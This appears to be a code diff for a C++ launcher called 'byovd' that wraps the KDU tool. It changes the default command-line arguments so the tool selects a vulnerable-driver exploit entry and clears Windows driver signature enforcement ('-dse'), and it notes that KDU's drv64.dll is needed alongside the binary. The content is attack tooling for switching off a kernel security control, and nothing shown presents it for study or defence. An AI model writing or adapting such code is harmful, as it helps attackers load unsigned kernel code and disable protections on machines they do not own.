@@ -13,12 +13,16 @@ constexpr wchar_t kFolder[] = L"byovd";
 constexpr wchar_t kIniName[] = L"byovd.ini";
 
 /*
- * Defaults follow KDU usage directly: choose a provider, patch DSE, exit. A
+ * Defaults follow KDU usage directly: -prv picks the vulnerable-driver entry,
+ * -dse is the switch that clears driver signature enforcement and exits. A
  * provider is a hardcoded exploit table, so the number is the only thing that
  * differs between machines - it lives in the ini, not in the binary.
+ *
+ * KDU's provider table is not embedded in its public source; it reads it from
+ * drv64.dll next to the executable, which has to be there too.
  */
-constexpr wchar_t kDefaultArguments[] = L"-prv {provider} -ps";
-constexpr wchar_t kDefaultProvider[] = L"11";
+constexpr wchar_t kDefaultArguments[] = L"-prv {provider} -dse";
+constexpr wchar_t kDefaultProvider[] = L"0";
 
 std::map<std::wstring, std::wstring> ReadIni(const std::wstring& path)
 {
